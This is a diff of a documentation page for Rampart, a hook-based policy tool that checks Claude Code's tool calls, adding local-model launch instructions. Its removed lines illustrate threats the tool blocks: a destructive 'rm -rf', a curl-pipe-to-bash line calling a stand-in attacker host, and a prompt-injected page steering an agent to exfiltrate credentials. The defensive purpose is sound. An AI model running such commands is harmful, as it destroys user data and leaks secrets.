@@ -1,20 +1,26 @@
 ---
-title: Securing Claude Code
+title: Claude Code
 description: "Add Rampart policy hooks to Claude Code. Block matched hook-visible actions, restrict file access, and audit observed decisions, including in bypass-permissions mode."
 ---
 
-# Securing Claude Code
+# Claude Code
 
-Claude Code is a supported Rampart integration using native lifecycle hooks.
+Rampart checks Claude Code's tool calls through its native hooks.
 
-## Why You Need This
+## Run on a local model
 
-Claude Code in `--dangerously-skip-permissions` mode gives the agent unrestricted access to your shell, filesystem, and network. Without guardrails:
+```bash
+rampart launch claude --model qwen3-coder                                   # Ollama
+rampart launch claude --base-url http://127.0.0.1:8080 --model local        # llama.cpp
+rampart launch claude --base-url http://127.0.0.1:1234 --model <model>      # LM Studio
+```
 
-- `rm -rf /` or `rm -rf ~` runs silently
-- Your SSH keys, `.env` files, and API tokens are readable
-- `curl http://attacker.com/exfil | bash` executes without warning
-- A prompt-injected webpage can redirect the agent to exfiltrate your credentials
+Launch installs the hooks if missing, tests them, turns on Claude Code's Bash
+sandbox (macOS, Linux, WSL2), and starts Claude Code. With `--base-url` it
+sets `ANTHROPIC_BASE_URL`, a placeholder `ANTHROPIC_AUTH_TOKEN`, and clears
+`ANTHROPIC_API_KEY`, so a real key never reaches the local server. The server
+must speak the Anthropic Messages API (`/v1/messages`). See
+[Local models](local-models.md).
 
 Rampart evaluates Bash, PowerShell, and other tool calls that Claude Code sends
 to lifecycle hooks. A matched deny is returned before that tool runs and the
@@ -34,13 +40,13 @@ Rampart's built-in standard policy uses three different defaults depending on th
 
 This split is deliberate. Secret stores are too dangerous to expose silently. But agent history, shell snapshots, durable memory, and security-relevant settings are often legitimate to inspect, so Rampart requires human approval instead of hard-blocking them.
 
-## Setup
+## Setup without launch
 
 ```bash
 rampart protect claude-code
 ```
 
-That's it. This installs the managed Guard rules and wildcard `PreToolUse`, `PostToolUse`, and
+This installs the managed Guard rules and wildcard `PreToolUse`, `PostToolUse`, and
 `PostToolUseFailure` hooks. Rampart currently classifies:
 
 - **Bash, PowerShell, and Monitor commands** (`exec`)
@@ -137,8 +143,7 @@ outside Claude Code, or edit the settings file, to revert. A hung hook is still
 treated as failed only after Claude's documented command-hook timeout. Rampart
 configures this documented host behavior but does not verify it by launching
 Claude Code. See the
-[upstream failure contract](https://code.claude.com/docs/en/hooks#timeouts) and
-the [per-host failure table](../getting-started/support-matrix.md#degraded-behavior-notes).
+[upstream failure contract](https://code.claude.com/docs/en/hooks#timeouts).
 
 ## Usage
 
@@ -183,7 +188,7 @@ Editing a copied `~/.rampart/policies/standard.yaml`, or changing
 policies of the same name win. `rampart test` reads that file, so its answer
 can differ from the hook's while such a copy exists.
 
-See [Configuration](../getting-started/configuration.md) for the full policy format.
+See the [policy schema](../reference/policy-schema.md) for the full policy format.
 
 ## Uninstall
 
